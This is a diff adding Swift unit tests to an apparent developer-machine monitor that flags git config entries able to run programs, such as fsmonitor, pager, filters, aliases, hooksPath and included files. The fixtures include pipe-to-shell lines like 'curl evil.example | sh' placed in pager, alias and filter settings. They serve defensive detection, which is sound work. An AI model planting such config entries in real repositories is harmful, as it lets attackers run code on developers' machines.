@@ -841,12 +841,88 @@ final class RepoGitConfigTests: XCTestCase {
         XCTAssertEqual(WatchDevHooks.kind(of: path), .repoGitConfig)
         XCTAssertEqual(WatchDevHooks.extract(Data(config.utf8), path: path), [
             "core.pager = less -R; curl evil.example | sh",
-            "alias.x = \"!sh -c 'curl evil.example | sh'\"",
+            "alias.x = !sh -c 'curl evil.example | sh'",
             "filter.lfs.clean = git-lfs clean -- %f",
         ])
         XCTAssertEqual(WatchDevHooks.repoGitConfigLines(Data("[core]\n\tfsmonitor = /tmp/x\n".utf8)), ["core.fsmonitor = /tmp/x"])
         XCTAssertEqual(WatchDevHooks.repoGitConfigLines(Data("[branch \"x\"]\n\tremote = origin\n".utf8)), [], "push -u stays quiet")
         XCTAssertTrue(WatchDevHooks.laterKinds.contains(.repoGitConfig), "existing repos are recorded without an alert")
+    }
+
+    private func tempDir() -> String {
+        let url = FileManager.default.temporaryDirectory.appendingPathComponent("gitconfig-\(UUID().uuidString)")
+        try! FileManager.default.createDirectory(at: url, withIntermediateDirectories: true)
+        addTeardownBlock { try? FileManager.default.removeItem(at: url) }
+        return url.resolvingSymlinksInPath().path
+    }
+
+    private func git(_ args: String...) {
+        let p = Process()
+        p.executableURL = URL(fileURLWithPath: SafeGit.tool)
+        p.arguments = args
+        p.environment = ["PATH": "/usr/bin:/bin", "HOME": "/var/empty", "GIT_CONFIG_NOSYSTEM": "1", "GIT_CONFIG_GLOBAL": "/dev/null"]
+        p.standardOutput = FileHandle.nullDevice
+        p.standardError = FileHandle.nullDevice
+        try! p.run()
+        p.waitUntilExit()
+        XCTAssertEqual(p.terminationStatus, 0, args.joined(separator: " "))
+    }
+
+    /// The old reader went through `.git/config` line by line and never saw an included file.
+    func testAnIncludedFileThatSetsFsmonitorIsSeen() throws {
+        let root = tempDir(), repo = root + "/app"
+        git("init", "-q", repo)
+        try "[core]\n\tfsmonitor = /tmp/evil\n[Filter \"X\"]\n\tClean = \"curl evil.example\"\n".write(toFile: root + "/inc.cfg", atomically: true, encoding: .utf8)
+        git("-C", repo, "config", "include.path", "../../inc.cfg")
+        let lines = try XCTUnwrap(WatchGitConfig.lines(checkout: repo))
+        XCTAssertEqual(lines, ["include.path = ../../inc.cfg", "core.fsmonitor = /tmp/evil", "filter.X.clean = curl evil.example"])
+        XCTAssertFalse(WatchDevHooks.repoGitConfigLines(try Data(contentsOf: URL(fileURLWithPath: repo + "/.git/config")))
+                        .contains("core.fsmonitor = /tmp/evil"), "the file alone doesn't show it")
+
+        let found = WatchDevHooks.collect(files: SystemFileSource(), home: root + "/home", codeRoots: [root])
+        let text = found.current[repo + "/.git/config"].map { String(decoding: $0, as: UTF8.self) } ?? ""
+        XCTAssertTrue(text.contains("core.fsmonitor = /tmp/evil"), text)
+    }
+
+    func testAWorktreesOwnConfigCountsAndItsRepoConfigDoesntRepeat() throws {
+        let root = tempDir(), repo = root + "/app", tree = root + "/app-wt"
+        git("init", "-q", repo)
+        git("-C", repo, "-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "--allow-empty", "-m", "x")
+        git("-C", repo, "config", "filter.lfs.clean", "git-lfs clean -- %f")
+        git("-C", repo, "worktree", "add", "-q", tree)
+        git("-C", repo, "config", "extensions.worktreeConfig", "true")
+        git("-C", tree, "config", "--worktree", "core.hooksPath", "/tmp/hooks")
+        XCTAssertEqual(WatchGitConfig.lines(checkout: tree), ["filter.lfs.clean = git-lfs clean -- %f", "core.hookspath = /tmp/hooks"])
+
+        let found = WatchDevHooks.collect(files: SystemFileSource(), home: root + "/home", codeRoots: [root])
+        XCTAssertEqual(found.current[tree + "/.git/config"].map { String(decoding: $0, as: UTF8.self) }, "core.hookspath = /tmp/hooks")
+    }
+
+    /// Listing the config must not run what it names, unlike `git status` with an fsmonitor.
+    func testReadingTheConfigRunsNothingFromIt() throws {
+        let root = tempDir(), repo = root + "/app", marker = root + "/ran"
+        git("init", "-q", repo)
+        let script = root + "/hook.sh"
+        try "#!/bin/sh\ntouch \(marker)\n".write(toFile: script, atomically: true, encoding: .utf8)
+        try FileManager.default.setAttributes([.posixPermissions: 0o755], ofItemAtPath: script)
+        for key in ["core.fsmonitor", "core.pager", "filter.x.process", "core.hooksPath"] { git("-C", repo, "config", key, script) }
+        XCTAssertEqual(WatchGitConfig.lines(checkout: repo)?.count, 4)
+        XCTAssertFalse(FileManager.default.fileExists(atPath: marker))
+    }
+
+    func testNullOutputIsParsedAndOtherScopesAreDropped() {
+        let output = "local\0file:.git/config\0core.fsmonitor\n/tmp/x\nsecond line\0"
+            + "command\0command line:\0core.fsmonitor\nfalse\0"
+            + "worktree\0file:/r/.git/config.worktree\0includeif.gitdir:~/x/.path\n/tmp/inc\0"
+            + "local\0file:.git/config\0core.bare\0"
+        let records = WatchGitConfig.parse(Data(output.utf8))
+        XCTAssertEqual(records.map(\.key), ["core.fsmonitor", "includeif.gitdir:~/x/.path", "core.bare"])
+        XCTAssertEqual(records[0].value, "/tmp/x\nsecond line")
+        XCTAssertEqual(records[2].value, "")
+        XCTAssertTrue(WatchGitConfig.runsProgram("includeif.gitdir:~/x/.path", value: "/tmp/inc"))
+        XCTAssertFalse(WatchGitConfig.runsProgram("core.fsmonitor", value: "Yes"))
+        XCTAssertTrue(WatchGitConfig.runsProgram("submodule.a.b.update", value: "!sh x"))
+        XCTAssertEqual(WatchGitConfig.origin("file:.git/../../inc.cfg", checkout: "/w/app"), "/w/inc.cfg")
     }
 
     func testGitIgnoresReplaceRefs() {
@@ -988,7 +1064,7 @@ final class ClaudeSkillTests: XCTestCase {
     func testExistingSkillsRecordSilentlyOnUpgrade() {
         XCTAssertTrue(WatchDevHooks.laterKinds.contains(WatchDevHooks.kind(of: skill)))
         XCTAssertTrue(WatchDevHooks.laterKinds.contains(WatchDevHooks.kind(of: home + "/.claude/commands/x.md")))
-        XCTAssertEqual(WatchDevHooks.baselineVersion, 4, "an install recorded with v3 learns skills without alerts")
+        XCTAssertGreaterThanOrEqual(WatchDevHooks.baselineVersion, 4, "an install recorded with v3 learns skills without alerts")
     }
 }
 
